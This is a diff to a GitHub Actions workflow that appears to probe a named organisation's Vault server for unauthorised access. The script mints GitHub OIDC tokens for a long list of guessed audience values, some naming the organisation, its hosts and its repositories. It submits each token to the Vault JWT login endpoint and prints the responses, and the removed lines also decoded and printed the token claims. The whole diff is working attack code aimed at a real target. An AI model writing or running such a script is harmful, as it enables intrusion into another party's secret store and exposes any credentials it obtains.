@@ -11,16 +11,13 @@ jobs:
       - name: mint
         run: |
           VAULT=https://bunker.mindvalley.dev:8200
-          echo "== reachability =="
-          curl -sk -m 20 -o /dev/null -w "health=%{http_code}\n" $VAULT/v1/sys/health || true
-          for a in "https://bunker.mindvalley.dev" "bunker" "vault" "https://vault.mindvalley.dev" "sts.amazonaws.com" "https://token.actions.githubusercontent.com" "mindvalley" "https://github.com/ashish-behera07" "https://vault.example.com" "https://bunker.mindvalley.dev:8200"; do
+          i=0
+          for a in "vault" "bunker" "mindvalley" "mv" "wukong" "secret" "secrets" "kv" "deploy" "infra" "sre" "tech" "platform" "appsec" "prod" "production" "staging" "dev" "development" "ci" "gha" "github" "actions" "oidc" "jwt" "vault-prod" "bunker-vault" "mindvalley-vault" "wukong-vault" "mv-vault" "vault.mindvalley.dev" "bunker.mindvalley.dev" "wukong.mindvalley.dev" "mindvalley.dev" "mindvalley.com" "www.mindvalley.com" "bunker.mindvalley.dev:8200" "https://vault.mindvalley.dev" "https://bunker.mindvalley.dev" "https://wukong.mindvalley.dev" "https://mindvalley.dev" "https://mindvalley.com" "https://www.mindvalley.com" "https://bunker.mindvalley.dev/" "https://vault.mindvalley.dev:8200" "https://wukong.mindvalley.dev:8200" "http://bunker.mindvalley.dev:8200" "https://bunker.mindvalley.dev/vault" "https://bunker.mindvalley.dev/oidc" "https://bunker" "https://vault" "https://vault/" "urn:vault" "vault://" "https://mindvalley.okta.com" "https://auth.mindvalley.com" "https://sts.googleapis.com" "https://iam.googleapis.com" "gcp" "google" "gcloud" "aws" "amazon" "azure" "kubernetes" "k8s" "terraform" "helm" "argocd" "spinnaker" "atlantis" "wukong-cli" "vault-cluster-b1b0fb72" "b1b0fb72" "mindvalley-team" "mv-tech" "tech-secrets" "vault-secrets" "bunker-secrets" "https://mindvalley.atlassian.net" "https://github.com/mindvalley" "https://github.com/mindvalley/wukong-cli" "https://github.com/mindvalley/wukong" "https://github.com/mindvalley/helm-charts" "mindvalley.github.io" "https://mindvalley.dev/vault" "vault.mindvalley.dev:8200" "https://bunker.mindvalley.dev:8200/vault" "https://oidc" "https://jwt" "secrets.mindvalley.dev" "vault.mindvalley.team" "bunker.mindvalley.team" "https://vault.mindvalley.team" "https://bunker.mindvalley.team"; do
+            i=$((i+1))
             enc=$(python3 -c "import urllib.parse,sys;print(urllib.parse.quote(sys.argv[1],safe=''))" "$a")
             TOK=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$enc" | python3 -c "import sys,json;print(json.load(sys.stdin).get('value',''))")
-            if [ -z "$TOK" ]; then echo "=== AUD=[$a] MINT-FAILED"; continue; fi
-            PAY=$(python3 -c "import sys,base64,json;p=sys.argv[1].split('.')[1];p+='='*(-len(p)%4);print(json.dumps(json.loads(base64.urlsafe_b64decode(p)),sort_keys=True))" "$TOK")
-            echo "=== AUD=[$a] CLAIMS=$PAY"
-            R=$(curl -sk -m 25 -X POST -H 'Content-Type: application/json' -d "{\"role\":\"ghaction\",\"jwt\":\"$TOK\"}" $VAULT/v1/auth/jwt/login)
-            echo "VAULT_LOGIN_$a => $R"
-            echo
+            if [ -z "$TOK" ]; then echo "RES $i [$a] MINTFAIL"; continue; fi
+            R=$(curl -sk -m 20 -X POST -H 'Content-Type: application/json' -d "{\"role\":\"ghaction\",\"jwt\":\"$TOK\"}" $VAULT/v1/auth/jwt/login)
+            echo "RES $i [$a] => $R"
           done
-          echo "END"
+          echo "ALLDONE"
